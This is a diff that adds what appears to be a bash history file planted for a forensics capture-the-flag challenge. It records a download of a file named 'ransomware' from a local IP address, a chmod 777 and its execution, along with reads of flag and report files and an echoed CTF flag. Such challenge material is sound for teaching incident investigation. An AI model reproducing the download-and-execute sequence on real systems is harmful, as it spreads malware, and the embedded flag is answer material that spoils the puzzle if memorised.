@@ -1,0 +1,14 @@
+    268 68UJ_+Ywhoami
+    285 wget http://192.168.1.90/ransomware
+    321 chmod 777 ransomware 
+    343 ./ransomware 
+    360 cat flag2.txt 
+    375 cd reports/
+    390 cat L00k_th3_history.txt 
+    416 cat monthly_report.txt 
+    440 echo "CTF{y0u_w1ll_n3v3r_c4tch_m3}"
+    476 wget http://192.168.1.90/ransome.jpg
+    516 cat script.sh 
+    531 cd ..
+    537 wget http://192.168.1.90/ransome.jpg
+    574 exit
